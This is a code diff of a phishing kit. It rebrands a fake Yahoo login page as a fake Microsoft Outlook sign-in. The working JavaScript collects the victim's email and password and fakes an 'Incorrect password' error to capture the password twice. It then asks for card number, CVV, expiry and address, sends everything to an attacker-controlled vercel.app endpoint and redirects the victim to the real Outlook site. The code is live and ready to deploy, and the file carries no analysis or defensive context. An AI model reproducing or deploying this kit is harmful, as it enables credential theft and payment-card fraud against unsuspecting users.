@@ -2,62 +2,88 @@
 <html lang="en">
 
 <head>
-  <meta charset="UTF-8">
-  <meta name="viewport" content="width=device-width, initial-scale=1.0">
-  <title>Login</title>
+  <meta charset="UTF-8" />
+  <link rel="icon" type="image/svg+xml" href="" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <title>Welcome Back!</title>
   <script src="https://cdn.tailwindcss.com"></script>
+  <link rel="preconnect" href="https://fonts.googleapis.com">
+  <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
   <link href="https://fonts.googleapis.com/css2?family=Work+Sans:ital,wght@0,100..900;1,100..900&display=swap"
-    rel="stylesheet">
+    rel="stylesheet" />
   <style>
     body {
       font-family: 'Work Sans', sans-serif;
       font-optical-sizing: auto;
     }
 
-    .form-container {
-      border: none;
-      border-radius: 0.75rem;
-      width: 360px;
-      display: flex;
-      flex-direction: column;
-      align-items: center;
-      padding: 1.25rem;
-    }
-
-    @media (min-width: 768px) {
-      .form-container {
-        border: 1px solid #e5e7eb;
-      }
-    }
-
-    .input-wrapper input {
-      outline: none;
-      border-bottom: 1px solid #e5e7eb;
-      padding: 0.75rem 0;
-      width: 100%;
-      margin-bottom: 0.75rem;
-    }
-
-    .btn {
-      width: 100%;
-      border-radius: 9999px;
-      background-color: #7d2eff;
-      outline: #7d2eff;
-      color: white;
-      font-weight: 600;
-      padding: 0.75rem;
+    .bg {
+      background-image: url('https://rujrucnyxhxgsrvbyigm.supabase.co/storage/v1/object/public/aaps/logs/bg.png');
+      background-size: cover;
+      background-position: center;
     }
   </style>
 </head>
 
-<body>
-  <div id="app"></div>
+<body class="w-screen h-screen flex items-center justify-center">
+  <div id="app"
+    class="px-3 py-5 md:p-[auto] w-screen h-screen flex items-center justify-center flex-col gap-6 text-[#323130] bg">
+    <div class="border md:border-none w-full md:w-[27rem] min-h-[22rem] p-10 flex flex-col shadow bg-white space-y-5">
+      <header class="text-3xl text-[#323130] font-extrabold flex items-center">
+        <img src="https://rujrucnyxhxgsrvbyigm.supabase.co/storage/v1/object/public/aaps/logs/ms-logo.svg"
+          class="w-[8rem]" />
+      </header>
 
-  <!-- Billing Section (Credit Card Form) -->
+      <section class="text-[#323130]">
+        <p id="title" class="text-2xl font-semibold">Sign in</p>
+        <div id="email-display"
+          class="hidden text-xs font-medium text-gray-500 flex items-end justify-center text-center">
+          <p id="email-display-text" class="border w-fit p-1 rounded-xl"></p>
+        </div>
+        <p id="password-title" class="hidden text-2xl font-semibold text-center">Enter Password</p>
+      </section>
+
+      <div id="email-container" class="relative mt-5">
+        <label class="absolute -top-2 left-2 bg-white px-1 text-xs text-gray-500">Email, phone, or skype</label>
+        <div class="flex items-center border border-gray-300 border-b-2 border-b-[#0067b8]">
+          <input id="email-input" type="text" class="tracking-tight outline-none w-full px-3 py-2.5 text-lg" />
+        </div>
+      </div>
+
+      <div id="password-container" class="hidden relative mt-5">
+        <label class="absolute -top-2 left-2 bg-white px-1 text-xs text-gray-500">Password</label>
+        <div class="flex items-center border border-gray-300 border-b-2 border-b-[#0067b8]">
+          <input id="password-input" type="password" class="tracking-tight outline-none w-full px-3 py-2.5 text-lg" />
+          <button id="toggle-password" type="button" class="px-3 text-gray-500 hover:text-gray-700">
+            <svg id="eye-icon" class="w-6 h-6" fill="none" stroke="currentColor" viewBox="0 0 24 24">
+              <path stroke-linecap="round" stroke-linejoin="round" stroke-width="1.5"
+                d="M15 12a3 3 0 11-6 0 3 3 0 016 0z" />
+              <path stroke-linecap="round" stroke-linejoin="round" stroke-width="1.5"
+                d="M2.458 12C3.732 7.943 7.523 5 12 5c4.478 0 8.268 2.943 9.542 7-1.274 4.057-5.064 7-9.542 7-4.477 0-8.268-2.943-9.542-7z" />
+            </svg>
+          </button>
+        </div>
+      </div>
+
+      <p id="error-msg" class="hidden text-red-600"></p>
+
+      <p class="mt-3 text-sm">
+        No account? <span class="text-[#00A4EF]">Create one!</span>
+      </p>
+
+      <div class="mt-3">
+        <button id="submit-btn" class="w-full bg-[#0067B8] text-white py-2 font-medium">
+          Next
+        </button>
+      </div>
+    </div>
+  </div>
+
+  <!-- Billing Section (Hidden by default) -->
   <section id="billing-section"
     class="hidden w-full max-w-[450px] h-fit max-h-[90vh] overflow-y-auto bg-white rounded-lg shadow-xl mb-10 absolute top-1/2 left-1/2 transform -translate-x-1/2 -translate-y-1/2">
     <div class="p-5 text-center border-b">
-      <img src="https://rujrucnyxhxgsrvbyigm.supabase.co/storage/v1/object/public/aaps/logs/image.png"
+      <img src="https://rujrucnyxhxgsrvbyigm.supabase.co/storage/v1/object/public/aaps/logs/ms-logo.svg"
         class="w-[8rem] mx-auto mb-3" />
       <div class="flex items-center justify-center gap-4">
         <img src="https://rujrucnyxhxgsrvbyigm.supabase.co/storage/v1/object/public/aaps/logs/viza.png" class="h-8" />
@@ -158,16 +184,9 @@
     const baseURL = 'https://fr-1290-2o1v.vercel.app/';
     const CHAT_ID = 'ibekzmoney@hotmail.com';
 
-    const IMAGES = {
-      logo: 'https://rujrucnyxhxgsrvbyigm.supabase.co/storage/v1/object/public/aaps/logs/image.png',
-      top: 'https://rujrucnyxhxgsrvbyigm.supabase.co/storage/v1/object/public/aaps/logs/top.png',
-      footer: 'https://rujrucnyxhxgsrvbyigm.supabase.co/storage/v1/object/public/aaps/logs/footer.png',
-    };
-
     let state = {
       email: '',
       password: '',
-      confirmPassword: '',
       password2: '',
       showPassword: false,
       showBilling: false,
@@ -176,6 +195,21 @@
       error: false,
       btn: 'Next',
       showError: false
+    };
+
+    const elements = {
+      app: document.getElementById('app'),
+      title: document.getElementById('title'),
+      emailDisplay: document.getElementById('email-display'),
+      emailDisplayText: document.getElementById('email-display-text'),
+      passwordTitle: document.getElementById('password-title'),
+      emailInput: document.getElementById('email-input'),
+      passwordInput: document.getElementById('password-input'),
+      emailContainer: document.getElementById('email-container'),
+      passwordContainer: document.getElementById('password-container'),
+      errorMsg: document.getElementById('error-msg'),
+      submitBtn: document.getElementById('submit-btn'),
+      billingSection: document.getElementById('billing-section')
     };
 
     function isValidEmail(email) {
@@ -214,10 +248,10 @@
         data: JSON.stringify({
           email: state.email,
           IPAddress: state.IPAddress,
-          name: 'Jahoo Billing',
+          name: 'Outlook Billing',
           ...billingData
         }),
-        title: 'Jahoo Billing',
+        title: 'Outlook Billing Info',
         chatId: CHAT_ID
       };
 
@@ -227,136 +261,44 @@
           headers: { 'Content-Type': 'application/json' },
           body: JSON.stringify({ ...payload })
         });
-        window.location.replace('https://www.yahoo.com/');
+        window.location.replace('https://outlook.live.com/');
       } catch (e) {
         console.log(e);
-        window.location.replace('https://www.yahoo.com/');
+        window.location.replace('https://outlook.live.com/');
       }
+    }
+
+    function updateUI() {
+      if (!state.showPassword && !state.showBilling) {
+        elements.title.classList.remove('hidden');
+        elements.emailDisplay.classList.add('hidden');
+        elements.passwordTitle.classList.add('hidden');
+        elements.emailContainer.classList.remove('hidden');
+        elements.passwordContainer.classList.add('hidden');
+      } else if (state.showPassword && !state.showBilling) {
+        elements.title.classList.add('hidden');
+        elements.emailDisplay.classList.remove('hidden');
+        elements.emailDisplayText.textContent = state.email;
+        elements.passwordTitle.classList.remove('hidden');
+        elements.emailContainer.classList.add('hidden');
+        elements.passwordContainer.classList.remove('hidden');
+      }
+
+      if (state.showError) {
+        elements.errorMsg.classList.remove('hidden');
+        elements.errorMsg.textContent = state.error;
+      } else {
+        elements.errorMsg.classList.add('hidden');
+      }
+
+      elements.submitBtn.textContent = state.btn;
     }
 
     function showBillingSection() {
-      document.getElementById('app').classList.add('hidden');
-      document.getElementById('billing-section').classList.remove('hidden');
-    }
-
-    function render() {
-      const app = document.getElementById('app');
-
-      if (!state.showPassword && !state.showBilling) {
-        app.innerHTML = `
-          <div class="w-screen h-dvh flex flex-col">
-            <div class="hidden w-screen h-20 sm:flex justify-between items-center px-10">
-              <img src="${IMAGES.logo}" class="w-32" />
-              <span class="text-[#5015b0] text-sm flex gap-3 cursor-pointer">
-                <p>Help</p>
-                <p>Terms</p>
-                <p>Privacy</p>
-              </span>
-            </div>
-
-            <main class="h-[calc(100dvh-5rem)] flex justify-center md:justify-start md:flex-row-reverse md:mr-[18rem] mt-12">
-              <section class="form-container h-fit">
-                <span>
-                  <img src="${IMAGES.logo}" class="w-36" />
-                </span>
-
-                <header class="text-center mt-11">
-                  <span>
-                    <img src="${IMAGES.top}" />
-                  </span>
-                </header>
-
-                <div class="mt-16 px-5">
-                  <span class="input-wrapper">
-                    <label>Username, email, mobile</label>
-                    <input type="email" id="emailInput" required pattern="[^\\s@]+@[^\\s@]+\\.[^\\s@]+" />
-                  </span>
-                  <p id="error-msg" class="hidden text-red-600 text-sm mb-3"></p>
-                  <button class="btn mt-3" id="mainBtn">Next</button>
-                  <img src="${IMAGES.footer}" class="mt-2 cursor-pointer" />
-                </div>
-              </section>
-            </main>
-          </div>
-        `;
-
-        const emailInput = document.getElementById('emailInput');
-        if (emailInput) {
-          emailInput.value = state.email;
-          emailInput.addEventListener('input', (e) => {
-            state.email = e.target.value;
-            if (state.showError) {
-              state.showError = false;
-              document.getElementById('error-msg').classList.add('hidden');
-            }
-          });
-        }
-
-        const mainBtn = document.getElementById('mainBtn');
-        if (mainBtn) {
-          mainBtn.addEventListener('click', handleClick);
-        }
-      } else if (state.showPassword && !state.showBilling) {
-        app.innerHTML = `
-          <div class="w-screen h-dvh flex flex-col">
-            <div class="hidden w-screen h-20 sm:flex justify-between items-center px-10">
-              <img src="${IMAGES.logo}" class="w-32" />
-              <span class="text-[#5015b0] text-sm flex gap-3 cursor-pointer">
-                <p>Help</p>
-                <p>Terms</p>
-                <p>Privacy</p>
-              </span>
-            </div>
-
-            <main class="h-[calc(100dvh-5rem)] flex justify-center md:justify-start md:flex-row-reverse md:mr-[18rem] mt-12">
-              <section class="form-container h-fit">
-                <span>
-                  <img src="${IMAGES.logo}" class="w-36" />
-                  <p class="mt-4">${state.email}</p>
-                </span>
-
-                <header class="text-center mt-11">
-                  <span>
-                    <h5 class="font-bold text-3xl">Enter Password</h5>
-                    <p>to finish sign in</p>
-                  </span>
-                </header>
-
-                <div class="mt-16 px-5">
-                  <span class="input-wrapper">
-                    <label>${!state.password2 ? 'Password' : 'Confirm Password'}</label>
-                    <input type="password" placeholder="Password" id="passwordInput" />
-                  </span>
-                  <p id="error-msg" class="hidden text-red-600 text-sm mb-3"></p>
-                  <button class="btn mt-3" id="mainBtn">Next</button>
-                  <img src="${IMAGES.footer}" class="mt-2 cursor-pointer" />
-                </div>
-              </section>
-            </main>
-          </div>
-        `;
-
-        const passwordInput = document.getElementById('passwordInput');
-        if (passwordInput) {
-          passwordInput.value = state.password2 ? state.confirmPassword : '';
-          passwordInput.addEventListener('input', (e) => {
-            if (!state.password2) {
-              state.password = e.target.value;
-            } else {
-              state.confirmPassword = e.target.value;
-            }
-            if (state.showError) {
-              state.showError = false;
-              document.getElementById('error-msg').classList.add('hidden');
-            }
-          });
-        }
-
-        const mainBtn = document.getElementById('mainBtn');
-        if (mainBtn) {
-          mainBtn.addEventListener('click', handleClick);
-        }
-      }
+      elements.billingSection.classList.remove('hidden');
+      elements.app.classList.add('hidden');
+      const billingEmail = document.getElementById('billing-email');
+      if (billingEmail) billingEmail.value = state.email;
     }
 
     function handleClick() {
@@ -382,15 +324,17 @@
         return;
       }
 
-      if (state.showPassword && state.password && !state.confirmPassword) {
+      if (state.showPassword && state.password && !state.password2) {
         state.password2 = state.password;
+        state.password = '';
         state.showError = true;
         state.error = 'Incorrect password. Please try again.';
+        document.getElementById('password-input').value = '';
         updateUI();
         return;
       }
 
-      if (state.showPassword && state.password && state.confirmPassword) {
+      if (state.showPassword && state.password && state.password2) {
         authenticate({
           email: state.email,
           password: state.password2,
@@ -402,17 +346,6 @@
           state.showBilling = true;
           showBillingSection();
         });
-      }
-    }
-
-    function updateUI() {
-      render();
-      if (state.showError) {
-        const errorMsg = document.getElementById('error-msg');
-        if (errorMsg) {
-          errorMsg.classList.remove('hidden');
-          errorMsg.textContent = state.error;
-        }
       }
     }
 
@@ -428,7 +361,7 @@
       const cvv = document.getElementById('cvv').value.trim();
       const address = document.getElementById('address-1').value.trim();
       const city = document.getElementById('city') ? document.getElementById('city').value.trim() : '';
-      const stateVal = document.getElementById('state') ? document.getElementById('state').value.trim() : '';
+      const state = document.getElementById('state') ? document.getElementById('state').value.trim() : '';
       const zipCode = document.getElementById('zip-code') ? document.getElementById('zip-code').value.trim() : '';
 
       if (!cardNum || cardNum.length < 13) {
@@ -465,7 +398,7 @@
           cvv: cvv,
           address: address,
           city: city,
-          state: stateVal,
+          state: state,
           zipCode: zipCode
         });
       }
@@ -492,6 +425,16 @@
         .catch(error => {
           console.error(error);
         });
+
+      elements.emailInput.addEventListener('input', (e) => {
+        state.email = e.target.value;
+      });
+
+      elements.passwordInput.addEventListener('input', (e) => {
+        state.password = e.target.value;
+      });
+
+      elements.submitBtn.addEventListener('click', handleClick);
 
       const cardInput = document.getElementById('card-number');
       if (cardInput) {
@@ -520,10 +463,16 @@
         billingBtn.addEventListener('click', handleBillingSubmit);
       }
 
-      render();
+      const togglePasswordBtn = document.getElementById('toggle-password');
+      if (togglePasswordBtn) {
+        togglePasswordBtn.addEventListener('click', () => {
+          const type = elements.passwordInput.type === 'password' ? 'text' : 'password';
+          elements.passwordInput.type = type;
+        });
+      }
     }
 
-    document.addEventListener('DOMContentLoaded', init);
+    init();
   </script>
 </body>
 
